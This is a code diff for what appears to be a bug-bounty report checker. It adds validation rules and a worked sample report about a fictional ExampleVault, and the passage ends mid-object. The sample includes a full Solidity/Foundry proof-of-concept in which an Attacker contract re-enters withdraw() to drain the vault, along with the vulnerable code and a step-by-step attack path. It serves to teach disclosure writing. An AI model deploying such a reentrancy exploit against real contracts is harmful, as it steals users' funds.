@@ -1,0 +1,112 @@
+  if (p === 'codehawks' && !has(s.toolsUsed)) add('warn', 'tools-missing', "List the tools you used. CodeHawks's template has a Tools Used section.");
+  if (!has(s.references)) add('tip', 'references-missing', 'Optional: link the docs, audits or code you relied on.');
+
+  // --- Hygiene ---
+  const inactive = {
+    immunefi: ['attackPath', 'likelihoodText', 'toolsUsed'],
+    cantina: ['impactCategory', 'riskBreakdown', 'toolsUsed'],
+    codehawks: ['attackPath', 'likelihoodText', 'impactCategory', 'riskBreakdown'],
+  }[p] || [];
+  const placeholders = TEXT_FIELDS.filter((key) => !inactive.includes(key) && PLACEHOLDER_RE.test(String(s[key] || '')));
+  if (placeholders.length) {
+    add('block', 'placeholders', 'Remove placeholder text (TODO, TBD, [insert ...]) from: ' + placeholders.map((k) => FIELD_LABELS[k]).join(', ') + '.');
+  }
+  const body = [s.title, s.summary, s.details, s.attackPath, s.impactText, s.riskBreakdown].join('\n');
+  if (FUTURE_RE.test(body)) {
+    add('tip', 'future-language', 'Some sentences describe a hypothetical or future change. Cantina treats speculation about future code as invalid; show the path against the code in scope today.');
+  }
+
+  const blockers = checks.filter((c) => c.level === 'block').length;
+  const warnings = checks.filter((c) => c.level === 'warn').length;
+  const tips = checks.filter((c) => c.level === 'tip').length;
+  const anyContent = TEXT_FIELDS.some((key) => has(s[key])) || s.knownIssuesChecked || s.localForkChecked;
+  let status;
+  if (!anyContent) status = 'empty';
+  else if (blockers > 0) status = 'blocked';
+  else if (warnings > 0) status = 'almost';
+  else status = 'ready';
+
+  return { status, blockers, warnings, tips, checks, platform: platform.name };
+}
+
+// ---------------------------------------------------------------------------
+// Worked sample (fictional target: ExampleVault)
+// ---------------------------------------------------------------------------
+
+const SAMPLE_POC_CODE = `// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.24;
+
+import {Test} from "forge-std/Test.sol";
+import {ExampleVault} from "../src/ExampleVault.sol";
+
+contract Attacker {
+    ExampleVault public immutable vault;
+    uint256 public rounds;
+
+    constructor(ExampleVault _vault) payable {
+        vault = _vault;
+    }
+
+    function attack() external payable {
+        vault.deposit{value: msg.value}();
+        vault.withdraw();
+    }
+
+    receive() external payable {
+        if (address(vault).balance > 0) {
+            rounds += 1;
+            vault.withdraw();
+        }
+    }
+}
+
+contract ExampleVaultTest is Test {
+    ExampleVault vault;
+
+    function setUp() public {
+        vm.createSelectFork(vm.envString("RPC_URL"), 21_000_000);
+        vault = ExampleVault(0x2222222222222222222222222222222222222222);
+    }
+
+    function testReentrancyDrainsVault() public {
+        uint256 vaultBefore = address(vault).balance;
+        Attacker attacker = new Attacker(vault);
+        attacker.attack{value: 1 ether}();
+        emit log_named_decimal_uint("vault ETH before", vaultBefore, 18);
+        emit log_named_decimal_uint("attacker ETH after", address(attacker).balance, 18);
+        assertEq(address(vault).balance, 0);
+        assertEq(address(attacker).balance, 43 ether);
+    }
+}`;
+
+const SAMPLE_DETAILS = [
+  '`withdraw()` reads the caller\'s balance, sends it with a raw `call`, and only then writes `balance[msg.sender] = 0`:',
+  '',
+  '```solidity',
+  'function withdraw() external {',
+  '    uint256 amount = balance[msg.sender];',
+  '    (bool ok, ) = msg.sender.call{value: amount}("");',
+  '    require(ok, "ETH transfer failed");',
+  '    balance[msg.sender] = 0;',
+  '}',
+  '```',
+  '',
+  'The raw call hands control to the caller while `balance[msg.sender]` still holds the old value. There is no reentrancy guard and no other check that limits a second withdrawal in the same transaction.',
+].join('\n');
+
+const SAMPLE = {
+  assetName: 'ExampleVault',
+  assetUrl: '0x2222222222222222222222222222222222222222',
+  commit: '3f2a9c1d4b5e6f708192a3b4c5d6e7f8091a2b3c',
+  location: 'src/ExampleVault.sol lines 41–58, function `withdraw` (audit commit 3f2a9c1)',
+  title: 'Reentrancy in `withdraw` lets an attacker drain all ETH from ExampleVault',
+  summary:
+    'ExampleVault sends ETH to the caller before it sets `balance[msg.sender]` to zero (src/ExampleVault.sol lines 41–58). A depositor can re-enter `withdraw` from its receive hook and withdraw the same balance again and again. On the local fork the attacker drains 42.00 ETH deposited by three other users, worth about $84,000 at the fork block price of $2,000 per ETH.',
+  details: SAMPLE_DETAILS,
+  attackPath: [
+    '1. The attacker deploys an `Attacker` contract with a `receive()` hook and calls `deposit()` with 1.00 ETH. `balance[attacker]` is 1.00 ETH and the vault holds 43.00 ETH.',
+    '2. The attacker calls `withdraw()`. The vault reads `amount = 1.00 ETH` and sends 1.00 ETH to the attacker contract.',
+    '3. In `receive()`, the attacker calls `withdraw()` again while `balance[attacker]` is still 1.00 ETH. Steps 2 and 3 repeat until the vault is empty: 43.00 ETH has been sent to the attacker.',
+    "4. The attacker keeps 42.00 ETH of other depositors' funds. The three depositors can no longer withdraw.",
+  ].join('\n'),
+  impactText:
